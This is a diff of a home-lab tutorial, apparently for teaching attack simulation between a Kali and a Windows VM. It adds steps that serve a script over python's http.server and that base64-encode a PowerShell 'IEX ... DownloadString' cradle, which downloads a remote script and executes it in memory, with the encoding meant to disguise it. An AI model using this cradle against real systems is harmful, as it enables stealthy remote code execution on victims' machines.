@@ -52,6 +52,16 @@ python3 -m http.server 8080
 | `"Lab test: script ran" \| Out-File "$env:TEMP\lab-test.txt"` | Saves a `.txt` file in Window's temproary folders, and writes "`Lab test: script ran`". `Out-File` is a PowerShell command saves the string into the `.txt` file. `$env:TEMP\lab-test.txt` shortcut that creates the destination path (to the users' temp folder) |
 | `EOF` | Closes the `.txt` file which finishes writiing inside `updates.ps1` |
 | `python3 -m http.server 8080` | Launches a Python built-in server on TCP port 8080 to serve files over | 
+* This creates a web server running on the Kali Linux VM so that the Windows VM can download the file, which is realistic to how a real attacker would host a payload 
+* **Encode the command** that will be ran on the target machinie, to somewhat disguise the command from first glance like a real attacker:
+```bash
+echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:8080/update.ps1')" | iconv -t UTF-16LE | base64 -w 0; echo
+```
+| Script | What it does |
+| :--- | :--- |
+| `IEX (New-Object Net.WebClient)` | "Invoke-Expression"; runs whatever text comes back from the download. `New-Object Net.WebClient` creates a .NET object which can make HTTP requests. |
+| `DownloadString('http://192.168.20.12:8080/update.ps1')` | Pulls the script (`updates.ps1`) over HTTP from the web server without without having to save it to disk |
+| `iconv -t UTF-16LE` \| `base64 -w 0` | Encodes the command with UTF-16LE, then to Base64 (to turn into ASCII text). `-w 0` disables line wrapping to make the encoded text one unbroken string |
 
 <br><br>
 
